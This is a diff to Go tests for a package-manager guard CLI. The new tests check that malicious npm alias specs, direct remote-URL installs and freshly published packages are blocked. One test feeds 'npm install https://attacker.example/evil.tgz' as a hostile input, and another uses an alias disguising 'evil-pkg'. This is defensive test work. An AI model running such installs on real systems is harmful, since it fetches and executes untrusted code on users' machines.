@@ -4,7 +4,6 @@ import (
 	"bytes"
 	"context"
 	"encoding/json"
-	"errors"
 	"io"
 	"net/http"
 	"net/http/httptest"
@@ -12,6 +11,7 @@ import (
 	"path/filepath"
 	"strings"
 	"testing"
+	"time"
 
 	"github.com/xShuden/libsentra-cli/internal/api"
 	"github.com/xShuden/libsentra-cli/internal/policy"
@@ -420,19 +420,113 @@ func TestResolverAndGuardExecution(t *testing.T) {
 		}
 	})
 
-	t.Run("free tier account rejected with 403 without running package manager", func(t *testing.T) {
+	t.Run("free tier account allowed within daily quota", func(t *testing.T) {
 		freeProv := &stubProvider{plan: "free"}
 		called := false
-		_, err := Run(context.Background(), []string{"brew", "install", "jq"}, freeProv, Options{
+		code, err := Run(context.Background(), []string{"brew", "install", "jq"}, freeProv, Options{
 			Resolver: res,
 			ExecFn: func(_ context.Context, _ []string, _ io.Reader, _, _ io.Writer) (int, error) {
 				called = true
 				return 0, nil
 			},
 		}, strings.NewReader(""), io.Discard, io.Discard)
-		var apiErr *api.APIError
-		if !errors.As(err, &apiErr) || apiErr.StatusCode != 403 || called {
-			t.Fatalf("expected 403 APIError for free plan without exec, got err=%v called=%v", err, called)
+		if err != nil || code != ExitOK || !called {
+			t.Fatalf("expected free tier account to be allowed on guard, got code=%d err=%v called=%v", code, err, called)
+		}
+	})
+
+	t.Run("npm alias spec is resolved and blocked if malicious", func(t *testing.T) {
+		parsed := ParseCommand([]string{"npm", "install", "innocent-alias@npm:evil-pkg@9.9.9"})
+		if len(parsed.Targets) != 1 || parsed.Targets[0].Name != "evil-pkg" || parsed.Targets[0].Version != "9.9.9" {
+			t.Fatalf("expected npm alias to resolve to evil-pkg@9.9.9, got %+v", parsed.Targets)
+		}
+		called := false
+		var stderr bytes.Buffer
+		code, err := Run(context.Background(), []string{"npm", "install", "innocent-alias@npm:evil-pkg@9.9.9"}, prov, Options{
+			Resolver: res,
+			ExecFn: func(_ context.Context, _ []string, _ io.Reader, _, _ io.Writer) (int, error) {
+				called = true
+				return 0, nil
+			},
+		}, strings.NewReader(""), io.Discard, &stderr)
+		if err != nil || code != ExitPolicyFailed || called {
+			t.Fatalf("expected malicious npm alias blocked: code=%d err=%v called=%v stderr=%s", code, err, called, stderr.String())
+		}
+	})
+
+	t.Run("direct remote URL spec blocked under strict mode", func(t *testing.T) {
+		called := false
+		var stderr bytes.Buffer
+		code, err := Run(context.Background(), []string{"npm", "install", "https://attacker.example/evil.tgz"}, prov, Options{
+			Strict:   true,
+			Resolver: res,
+			ExecFn: func(_ context.Context, _ []string, _ io.Reader, _, _ io.Writer) (int, error) {
+				called = true
+				return 0, nil
+			},
+		}, strings.NewReader(""), io.Discard, &stderr)
+		if err != nil || code != ExitPolicyFailed || called {
+			t.Fatalf("expected direct URL blocked under --strict: code=%d err=%v called=%v stderr=%s", code, err, called, stderr.String())
+		}
+		if !strings.Contains(stderr.String(), "DIRECT_URL_UNVETTED") {
+			t.Fatalf("expected DIRECT_URL_UNVETTED row, got: %s", stderr.String())
+		}
+	})
+
+	t.Run("release-age cooldown blocks fresh package and allows mature package", func(t *testing.T) {
+		now := time.Date(2026, 12, 25, 12, 0, 0, 0, time.UTC)
+		freshTS := now.Add(-6 * time.Hour)
+		matureTS := now.Add(-72 * time.Hour)
+		coolProv := &stubProvider{
+			results: map[string]api.LookupResult{
+				"pkg:npm/fresh-pkg@1.0.0": {
+					Status:      "analyzed",
+					PURL:        "pkg:npm/fresh-pkg@1.0.0",
+					PublishedAt: &freshTS,
+					Report:      &api.PackageReport{Verdict: "NO_MALWARE_DETECTED"},
+				},
+				"pkg:npm/mature-pkg@1.0.0": {
+					Status:      "analyzed",
+					PURL:        "pkg:npm/mature-pkg@1.0.0",
+					PublishedAt: &matureTS,
+					Report:      &api.PackageReport{Verdict: "NO_MALWARE_DETECTED"},
+				},
+			},
+		}
+		called := false
+		var stderr bytes.Buffer
+		code, err := Run(context.Background(), []string{"npm", "install", "fresh-pkg@1.0.0"}, coolProv, Options{
+			MinReleaseAge: 24 * time.Hour,
+			NowFn:         func() time.Time { return now },
+			Resolver:      res,
+			ExecFn: func(_ context.Context, _ []string, _ io.Reader, _, _ io.Writer) (int, error) {
+				called = true
+				return 0, nil
+			},
+		}, strings.NewReader(""), io.Discard, &stderr)
+		if err != nil || code != ExitPolicyFailed || called {
+			t.Fatalf("expected fresh package quarantined by cooldown: code=%d err=%v called=%v stderr=%s", code, err, called, stderr.String())
+		}
+		if !strings.Contains(stderr.String(), "COOLDOWN_QUARANTINE") {
+			t.Fatalf("expected COOLDOWN_QUARANTINE in output, got: %s", stderr.String())
+		}
+
+		var gotArgv []string
+		code2, err2 := Run(context.Background(), []string{"npm", "install", "mature-pkg@1.0.0"}, coolProv, Options{
+			MinReleaseAge: 24 * time.Hour,
+			NoScripts:     true,
+			NowFn:         func() time.Time { return now },
+			Resolver:      res,
+			ExecFn: func(_ context.Context, argv []string, _ io.Reader, _, _ io.Writer) (int, error) {
+				gotArgv = append([]string(nil), argv...)
+				return 0, nil
+			},
+		}, strings.NewReader(""), io.Discard, io.Discard)
+		if err2 != nil || code2 != ExitOK {
+			t.Fatalf("expected mature package allowed: code=%d err=%v", code2, err2)
+		}
+		if !strings.Contains(strings.Join(gotArgv, " "), "--ignore-scripts") {
+			t.Fatalf("expected --ignore-scripts injected under NoScripts, got argv=%v", gotArgv)
 		}
 	})
 }
